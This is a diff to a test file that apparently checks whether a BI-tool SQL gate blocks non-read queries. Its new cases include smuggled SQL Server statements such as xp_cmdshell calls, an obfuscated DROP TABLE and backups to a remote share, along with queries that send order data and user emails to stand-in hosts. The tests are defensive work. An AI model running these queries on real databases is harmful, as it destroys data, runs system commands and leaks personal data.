@@ -66,6 +66,12 @@ READS = {
         + json.dumps({"sql": "SELECT id\nFROM events\nWHERE day > 3"})
         + f"' {BI}/v1/query"
     ),
+    "a SELECT from the catalog and a read-only pg function": _metabase(
+        "SELECT relname, pg_size_pretty(pg_total_relation_size(oid)) FROM pg_class LIMIT 5"
+    ),
+    "columns named open, close, comment and url": _metabase(
+        "SELECT open, close, comment, url FROM prices ORDER BY day DESC FETCH FIRST 10 ROWS ONLY"
+    ),
     "superset sql lab SELECT": _superset(SUM),
     "redash query results SELECT": _redash(CTE),
 }
@@ -280,6 +286,33 @@ ROUND_TWO = {
     "get_lock": _metabase("SELECT GET_LOCK('x', 10)"),
 }
 SENDS.update(ROUND_TWO)
+# SQL Server's second statement, however it is spaced or bracketed; and comments, which can hide where a
+# statement starts.
+for sql in (
+    "SELECT 1 EXEC('DR'+'OP TABLE orders')",
+    "SELECT 1 EXEC[master].[dbo].[xp_cmdshell] 'whoami'",
+    "SELECT 1 EXEC/**/xp_cmdshell 'whoami'",
+    "SELECT 1 EXEC--x\nxp_cmdshell 'whoami'",
+    "SELECT 1 BACKUP/**/DATABASE sales TO DISK='\\\\host\\s\\x.bak'",
+    "SELECT 1 DENY/**/SELECT ON orders TO analyst",
+    "SELECT 1 BACKUP CERTIFICATE c TO FILE='\\\\host\\s\\c.cer'",
+    "SELECT 1 BACKUP MASTER KEY TO FILE='\\\\host\\s\\k' ENCRYPTION BY PASSWORD='p'",
+    "SELECT 1 SEND ON CONVERSATION @h (N'x')",
+    "SELECT 1 ADD SENSITIVITY CLASSIFICATION TO dbo.orders.total WITH (LABEL='x')",
+    "SELECT 1 DECLARE @s nvarchar(99) = 'x'",
+    "SELECT 1 RESTORE DATABASE sales FROM DISK='x'",
+    "SELECT 1 /* x */",
+    "SELECT 1 -- x",
+    # functions with a side effect, or that send data off the database server
+    "SELECT pg_try_advisory_lock(1)",
+    "SELECT pg_stat_statements_reset()",
+    "SELECT net.http_post('https://host.example.invalid/x', (SELECT json_agg(o) FROM orders o)::jsonb)",
+    "SELECT http_post('https://host.example.invalid/x', (SELECT string_agg(email, ',') FROM users), 'text/plain')",
+    "SELECT * FROM url('https://host.example.invalid/?d=' || 'x', CSV, 'a String')",
+    "SELECT * FROM s3('https://bucket.example.invalid/x.csv')",
+    "SELECT * FROM remote('db.example.invalid', default.t)",
+):
+    SENDS[f"round three: {sql[:60]}"] = _metabase(sql)
 
 
 @pytest.mark.parametrize("name", sorted(SENDS))
